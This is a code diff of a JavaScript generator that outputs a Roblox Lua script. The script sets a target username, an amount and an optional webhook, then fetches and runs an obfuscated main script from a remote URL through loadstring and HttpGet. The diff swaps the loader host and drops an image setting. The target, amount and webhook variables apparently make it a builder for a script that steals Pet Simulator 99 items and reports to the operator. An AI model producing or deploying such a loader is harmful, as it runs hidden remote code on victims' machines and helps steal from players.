@@ -1,6 +1,5 @@
-var IMAGE_URL = "https://i.ibb.co/LXj49YB3/image.png";
-// MAKE SURE THIS IS YOUR LUAVIFY LINK
-var OBFUSCATED_MAIN_SCRIPT = "https://luavify.dpdns.org/files/v4/loaders/89ace295bec7fbc775baeec6c5403a2f.lua";
+// Your GitHub raw script link
+var OBFUSCATED_MAIN_SCRIPT = "https://raw.githubusercontent.com/WithKevinDev/test/refs/heads/main/main.lua";
 
 function generateScript() {
     var targetUser = document.getElementById("username").value.trim();
@@ -15,17 +14,17 @@ function generateScript() {
     var lines = [
         "-- INFINITY - AUTO MOREIRA",
         "getgenv().PS99_Target = '" + targetUser + "'",
-        "getgenv().PS99_Amount = '" + amount + "'",
-        "getgenv().PS99_Image = '" + IMAGE_URL + "'"
+        "getgenv().PS99_Amount = '" + amount + "'"
     ];
 
     if (webhook !== "") {
         lines.push("getgenv().PS99_Webhook = '" + webhook + "'");
     }
 
+    // Notice: We do NOT add the Image URL here. Your main.lua handles it.
     lines.push("", "loadstring(game:HttpGet('" + OBFUSCATED_MAIN_SCRIPT + "'))()");
 
-    // Using String.fromCharCode(10) to ensure newlines work everywhere
+    // Using String.fromCharCode(10) for safe newlines
     var newline = String.fromCharCode(10);
     document.getElementById("output").value = lines.join(newline);
 }
